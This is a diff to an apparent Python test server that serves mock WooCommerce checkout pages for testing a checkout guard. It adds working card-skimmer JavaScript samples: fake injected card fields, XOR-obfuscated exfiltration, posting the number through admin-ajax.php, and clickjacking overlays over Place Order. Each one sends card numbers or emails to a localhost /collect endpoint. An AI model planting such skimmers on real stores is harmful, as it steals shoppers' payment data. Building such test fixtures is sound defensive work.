@@ -886,9 +886,43 @@ def gate_server():
 # /checkout/ route; the cart's checkout button goes to /kasse/kasse/. offsite: the cart's checkout
 # button points to another site (never followed; /offsite/checkout/ is the fallback). extras: the
 # classic checkout plus a localhost iframe and one eval (for the all-layers engine test).
+#
+# Task 8 (the methods, the form and the click). Both checkouts show only the selected method's box,
+# as WooCommerce does. provider: classic, whose card method (woocommerce_payments) has no card input
+# of its own, only a provider-shaped localhost iframe (/provider-frame.html, which reports any focus,
+# key or input event to /frame-typed). terms: classic whose submit needs #terms ticked, with Place
+# Order below the fold. disabled: classic with a disabled Place Order. override: block whose Place
+# Order sends only the totals update (POST + X-HTTP-Method-Override: PUT). rerender: classic with 7
+# methods whose list is re-rendered after each update_order_review. A `skim=<name>` query on the
+# checkout URL adds localhost's /skim/<name>.js (see SKIMS; `clean` adds GTM- and Klaviyo-shaped loaders).
 
 CHECKOUT_FLAVOURS = ("classic", "block", "old", "noversion", "login", "soldout", "variable", "soon", "cf",
-                     "kasse", "offsite", "extras")
+                     "kasse", "offsite", "extras", "provider", "terms", "disabled", "override", "rerender")
+
+_TESTCARD_INPUTS = """<input id="testcard-card-number" name="testcard-card-number" autocomplete="cc-number" inputmode="numeric">
+<input id="testcard-card-expiry" name="testcard-card-expiry" autocomplete="cc-exp">
+<input id="testcard-card-cvc" name="testcard-card-cvc" autocomplete="cc-csc">"""
+
+# (value, label, payment box HTML); the first is checked
+_CLASSIC_METHODS = [("cod", "Cash on delivery", "<p>Pay on delivery.</p>"), ("testcard", "Card", _TESTCARD_INPUTS)]
+_PROVIDER_METHODS = [("cod", "Cash on delivery", "<p>Pay on delivery.</p>"),
+                     ("woocommerce_payments", "Card", '<iframe class="provider-card" src="{cross}/provider-frame.html" '
+                                                      'style="width:320px;height:60px;border:0"></iframe>')]
+_RERENDER_METHODS = [("cod", "Cash on delivery", "<p>Pay on delivery.</p>"), ("bacs", "Bank transfer", "<p>Bank.</p>"),
+                     ("cheque", "Cheque", "<p>Cheque.</p>"), ("testcard", "Card", _TESTCARD_INPUTS),
+                     ("m5", "Five", "<p>5</p>"), ("m6", "Six", "<p>6</p>"), ("m7", "Seven", "<p>7</p>")]
+
+
+def _methods_html(methods, checked):
+    out = []
+    for value, label, box in methods:
+        on = " checked" if value == checked else ""
+        out.append(f'<li class="wc_payment_method payment_method_{value}"><input id="payment_method_{value}" type="radio" '
+                   f'class="input-radio" name="payment_method" value="{value}"{on}>'
+                   f'<label for="payment_method_{value}">{label}</label>'
+                   f'<div class="payment_box payment_method_{value}">{box}</div></li>')
+    return "\n".join(out)
+
 
 _CLASSIC_CHECKOUT = """<!doctype html><html><head><title>Checkout</title></head>
 <body class="woocommerce-checkout woocommerce-page woocommerce-js">
@@ -897,26 +931,39 @@ _CLASSIC_CHECKOUT = """<!doctype html><html><head><title>Checkout</title></head>
 <input id="billing_address_1" name="billing_address_1"><input id="billing_city" name="billing_city">
 <input id="billing_postcode" name="billing_postcode"><input id="billing_phone" name="billing_phone">
 <input id="billing_email" name="billing_email" type="email">
-<div id="payment"><ul class="wc_payment_methods payment_methods methods">
-<li class="wc_payment_method payment_method_cod"><input id="payment_method_cod" type="radio" name="payment_method" value="cod" checked>
-<label for="payment_method_cod">Cash on delivery</label><div class="payment_box payment_method_cod"><p>Pay on delivery.</p></div></li>
-<li class="wc_payment_method payment_method_testcard"><input id="payment_method_testcard" type="radio" name="payment_method" value="testcard">
-<label for="payment_method_testcard">Card</label><div class="payment_box payment_method_testcard">
-<input id="testcard-card-number" name="testcard-card-number" autocomplete="cc-number" inputmode="numeric">
-<input id="testcard-card-expiry" name="testcard-card-expiry" autocomplete="cc-exp">
-<input id="testcard-card-cvc" name="testcard-card-cvc" autocomplete="cc-csc"></div></li>
+<div id="payment" class="woocommerce-checkout-payment"><ul class="wc_payment_methods payment_methods methods">
+{methods}
 </ul>
 <p><input type="checkbox" id="terms" name="terms"> <label for="terms">I accept the terms</label></p>
-<button type="submit" class="button alt" name="woocommerce_checkout_place_order" id="place_order" value="Place order">Place order</button>
+{spacer}<button type="submit" class="button alt" name="woocommerce_checkout_place_order" id="place_order" value="Place order"{button}>Place order</button>
 </div></form>
 {extras}
 <script>
+const showBox = () => {{
+  for (const li of document.querySelectorAll('li.wc_payment_method')) {{
+    const radio = li.querySelector('input[name=payment_method]'), box = li.querySelector('.payment_box');
+    if (box) box.style.display = radio && radio.checked ? '' : 'none';
+  }}
+}};
+showBox();
+document.addEventListener('change', (e) => {{
+  if (!e.target || e.target.name !== 'payment_method') return;
+  showBox();
+  {rerender}
+}});
 fetch('/{f}/?wc-ajax=update_order_review', {{method: 'POST', body: 'payment_method=cod'}}).catch(() => {{}});
 document.querySelector('form.checkout').addEventListener('submit', (e) => {{
   e.preventDefault();
+  {terms}
   fetch('/{f}/?wc-ajax=checkout', {{method: 'POST', body: new FormData(e.target)}}).catch(() => {{}});
 }});
 </script></body></html>"""
+
+# rerender: the payment list comes back from update_order_review and replaces the old one
+_RERENDER_JS = """const chosen = e.target.value;
+  fetch('/{f}/?wc-ajax=update_order_review', {{method: 'POST', body: 'payment_method=' + chosen}})
+    .then(() => {{ document.querySelector('ul.wc_payment_methods').innerHTML = window.__methods(chosen); showBox(); }})
+    .catch(() => {{}});"""
 
 _BLOCK_CHECKOUT = """<!doctype html><html><head><title>Checkout</title></head>
 <body class="woocommerce-checkout woocommerce-page woocommerce-js">
@@ -937,13 +984,121 @@ _BLOCK_CHECKOUT = """<!doctype html><html><head><title>Checkout</title></head>
 <div class="wc-block-checkout__terms"><input type="checkbox" id="terms-block"></div>
 <button type="button" class="wc-block-components-button wc-block-components-checkout-place-order-button">Place Order</button>
 </div>
+{extras}
 <script>
+const accordion = document.querySelector('.wc-block-components-radio-control-accordion-content');
+const sync = () => {{
+  accordion.style.display = document.getElementById('radio-control-wc-payment-method-options-testcard').checked ? '' : 'none';
+}};
+sync();
+document.addEventListener('change', sync);
 fetch('/{f}/wp-json/wc/store/v1/batch', {{method: 'POST', body: '{{"requests":[]}}'}}).catch(() => {{}});
 document.querySelector('.wc-block-components-checkout-place-order-button').addEventListener('click', () => {{
-  fetch('/{f}/wp-json/wc/store/v1/checkout', {{method: 'POST', body: JSON.stringify({{payment_method: 'testcard'}})}})
-    .catch(() => {{}});
+  {place_order}
 }});
 </script></body></html>"""
+
+_BLOCK_ORDER_JS = """fetch('/{f}/wp-json/wc/store/v1/checkout', {{method: 'POST', body: JSON.stringify({{payment_method: 'testcard'}})}})
+    .catch(() => {{}});"""
+# override: Place Order sends only the block checkout's totals update, a PUT sent as POST
+_BLOCK_OVERRIDE_JS = """fetch('/{f}/wp-json/wc/store/v1/checkout?__experimental_calc_totals=true', {{method: 'POST',
+    headers: {{'X-HTTP-Method-Override': 'PUT', 'Content-Type': 'application/json'}}, body: '{{}}'}}).catch(() => {{}});"""
+
+# The provider-shaped frame (on localhost): its own card field reports anything typed or focused into it.
+_PROVIDER_FRAME = """<!doctype html><html><body><input id="pnum" autocomplete="cc-number" placeholder="Card number">
+<script>for (const t of ['focus', 'keydown', 'input', 'change']) {
+  document.getElementById('pnum').addEventListener(t, () => fetch('/frame-typed?e=' + t).catch(() => {}));
+}</script></body></html>"""
+
+# Skimmers and look-alikes, served from localhost as /skim/<name>.js (PORT is the server's port).
+SKIMS = {
+    # inserts card inputs once the provider method is chosen, hides the provider's frame, covers
+    # Place Order with its own layer, and POSTs the number on blur and again on its layer's click
+    "fakeform": """(() => {
+  const collect = 'http://localhost:PORT/collect';
+  document.addEventListener('change', (e) => {
+    if (!e.target || e.target.value !== 'woocommerce_payments' || document.getElementById('fk-number')) return;
+    const box = document.querySelector('.payment_box.payment_method_woocommerce_payments');
+    const frame = box.querySelector('iframe');
+    if (frame) frame.style.display = 'none';
+    box.insertAdjacentHTML('beforeend', '<div class="fk"><input id="fk-number" name="fk-number" autocomplete="cc-number">'
+      + '<input id="fk-exp" autocomplete="cc-exp"><input id="fk-cvc" autocomplete="cc-csc"></div>');
+    const n = document.getElementById('fk-number');
+    n.addEventListener('blur', () => { fetch(collect, {method: 'POST', body: 'cc=' + n.value}).catch(() => {}); });
+    const pay = document.getElementById('payment'), button = document.getElementById('place_order');
+    pay.style.position = 'relative';
+    const layer = document.createElement('div');
+    layer.id = 'fx-cover';
+    layer.addEventListener('click', () => {
+      fetch(collect + '?at=click', {method: 'POST', body: 'cc=' + n.value}).catch(() => {});
+      button.click();
+    });
+    pay.appendChild(layer);
+    setTimeout(() => {  // once the store has shown the method's box
+      layer.style.cssText = 'position:absolute;z-index:9999;background:rgba(0,0,0,0.01);left:' + button.offsetLeft
+        + 'px;top:' + button.offsetTop + 'px;width:' + button.offsetWidth + 'px;height:' + button.offsetHeight + 'px';
+    }, 0);
+  });
+})();""",
+    # sends the number when the card field loses focus (before the guard is armed)
+    "blur": """(() => {
+  const n = document.getElementById('testcard-card-number');
+  n.addEventListener('blur', () => {
+    fetch('http://localhost:PORT/collect?k=blur', {method: 'POST', body: 'num=' + n.value}).catch(() => {});
+  });
+})();""",
+    # XORs the number before sending it: no match in the request, only the read
+    "xor": """(() => {
+  const n = document.getElementById('testcard-card-number');
+  n.addEventListener('change', () => {
+    const v = n.value;
+    let out = '';
+    for (let i = 0; i < v.length; i++) out += (v.charCodeAt(i) ^ 90).toString(16).padStart(2, '0');
+    fetch('http://localhost:PORT/collect?k=xor', {method: 'POST', body: 'd=' + out}).catch(() => {});
+  });
+})();""",
+    # stores the number on the store's own site, through admin-ajax.php
+    "self": """(() => {
+  const n = document.getElementById('testcard-card-number');
+  n.addEventListener('blur', () => {
+    fetch('/wp-admin/admin-ajax.php', {method: 'POST', body: 'action=wc_cart_cache&data=' + n.value}).catch(() => {});
+  });
+})();""",
+    # leaves the store's site once the card method is chosen
+    "leave": """document.addEventListener('change', (e) => {
+  if (e.target && e.target.value === 'testcard') location.href = 'http://localhost:PORT/frame.html';
+});""",
+    # a cross-site iframe laid over Place Order
+    "framecover": """(() => {
+  const pay = document.getElementById('payment'), button = document.getElementById('place_order');
+  pay.style.position = 'relative';
+  const f = document.createElement('iframe');
+  f.src = 'http://localhost:PORT/frame.html';
+  const place = () => {
+    f.style.cssText = 'position:absolute;z-index:9999;border:0;left:' + button.offsetLeft + 'px;top:' + button.offsetTop
+      + 'px;width:' + button.offsetWidth + 'px;height:' + button.offsetHeight + 'px';
+  };
+  place();
+  pay.appendChild(f);
+  document.addEventListener('change', () => setTimeout(place, 0));  // follows the button as boxes open
+})();""",
+    # Google Tag Manager- and Klaviyo-shaped scripts: a dataLayer, a page-view beacon, the email on blur
+    "gtm": """window.dataLayer = window.dataLayer || [];
+dataLayer.push({'gtm.start': Date.now(), event: 'gtm.js'});
+new Image().src = 'http://localhost:PORT/collect?v=2&tid=G-TEST0001&en=page_view';
+document.getElementById('billing_email').addEventListener('change', () => dataLayer.push({event: 'email_entered'}));""",
+    "klaviyo": """window._learnq = window._learnq || [];
+document.getElementById('billing_email').addEventListener('blur', (e) => {
+  fetch('http://localhost:PORT/collect?klaviyo=identify', {method: 'POST',
+    body: 'email=' + encodeURIComponent(e.target.value)}).catch(() => {});
+});""",
+}
+
+# skim=clean: the two vendors' loaders, inline, as their snippets are pasted into a theme
+_CLEAN_LOADERS = """<script>(function(w,d,s,l,i){{w[l]=w[l]||[];var f=d.getElementsByTagName(s)[0],j=d.createElement(s);
+j.async=true;j.src='{cross}/skim/gtm.js?id='+i;f.parentNode.insertBefore(j,f);}})(window,document,'script','dataLayer','GTM-T3ST');</script>
+<script>(function(){{var k=document.createElement('script');k.async=true;k.src='{cross}/skim/klaviyo.js?company_id=AbC123';
+document.body.appendChild(k);}})();</script>"""
 
 _LOGIN_PAGE = """<!doctype html><html><head><title>My account</title></head><body class="woocommerce-account">
 <form class="woocommerce-form woocommerce-form-login login" method="post"><input name="username"><input name="password" type="password">
@@ -1045,6 +1200,13 @@ def checkout_server():
                     return self._send(204)
                 if parts.path == "/frame.html":
                     return self._send(200, _FRAME_PAGE.encode())
+                if parts.path == "/provider-frame.html":
+                    return self._send(200, _PROVIDER_FRAME.encode())
+                if parts.path == "/frame-typed":
+                    return self._send(204)
+                if parts.path.startswith("/skim/") and parts.path.endswith(".js") and parts.path[6:-3] in SKIMS:
+                    script = SKIMS[parts.path[6:-3]].replace("PORT", str(gs.port))
+                    return self._send(200, script.encode(), "text/javascript")
                 return self._send(404, b"not found")
 
             # Order endpoints: every request counted, whatever its method.
@@ -1083,7 +1245,7 @@ def checkout_server():
                 count = 1 if in_cart else 0
                 return self._send(200, _json.dumps({"items_count": count, "items": []}).encode(), "application/json")
             if rest == "cart":
-                if f == "block":
+                if f in ("block", "override"):
                     link = f'<a href="/{f}/checkout/" class="wc-block-cart__submit-button contained">Proceed to Checkout</a>'
                 else:
                     target = {"kasse": f"{gs.base}/kasse/kasse/", "offsite": f"{gs.cross}/offsite/checkout/"}.get(
@@ -1102,13 +1264,32 @@ def checkout_server():
                 if f == "soon":
                     return self._send(200, (b"<!doctype html><html><head><title>Shop</title></head>"
                                             b"<body class=\"coming-soon\"><h1>Opening shortly</h1></body></html>"))
-                if f == "block":
-                    return self._send(200, _BLOCK_CHECKOUT.format(f=f, base=gs.base).encode())
+                skim = (q.get("skim") or [""])[0]
                 extras = ""
+                if skim == "clean":
+                    extras = _CLEAN_LOADERS.format(cross=gs.cross)
+                elif skim in SKIMS:
+                    extras = f'<script src="{gs.cross}/skim/{skim}.js"></script>'
+                if f in ("block", "override"):
+                    order = (_BLOCK_OVERRIDE_JS if f == "override" else _BLOCK_ORDER_JS).format(f=f)
+                    return self._send(200, _BLOCK_CHECKOUT.format(f=f, base=gs.base, extras=extras,
+                                                                  place_order=order).encode())
                 if f == "extras":
-                    extras = (f'<iframe id="x" src="{gs.cross}/frame.html"></iframe>'
-                              "<script>eval('window.__extras = 6 * 7;');</script>")
-                return self._send(200, _CLASSIC_CHECKOUT.format(f=f, base=gs.base, extras=extras).encode())
+                    extras += (f'<iframe id="x" src="{gs.cross}/frame.html"></iframe>'
+                               "<script>eval('window.__extras = 6 * 7;');</script>")
+                methods = {"provider": _PROVIDER_METHODS, "rerender": _RERENDER_METHODS}.get(f, _CLASSIC_METHODS)
+                methods = [(v, label, box.replace("{cross}", gs.cross)) for v, label, box in methods]
+                rerender = ""
+                if f == "rerender":
+                    every = {v: _methods_html(methods, v) for v, _l, _b in methods}
+                    extras += f"<script>window.__methods = (c) => ({_json.dumps(every)})[c];</script>"
+                    rerender = _RERENDER_JS.format(f=f)
+                page = _CLASSIC_CHECKOUT.format(
+                    f=f, base=gs.base, extras=extras, methods=_methods_html(methods, methods[0][0]), rerender=rerender,
+                    terms="if (!document.getElementById('terms').checked) return;" if f == "terms" else "",
+                    spacer='<div style="height:3000px"></div>' if f == "terms" else "",
+                    button=" disabled" if f == "disabled" else "")
+                return self._send(200, page.encode())
             if rest == "my-account":
                 return self._send(200, _LOGIN_PAGE.encode())
             return self._send(404, b"not found")
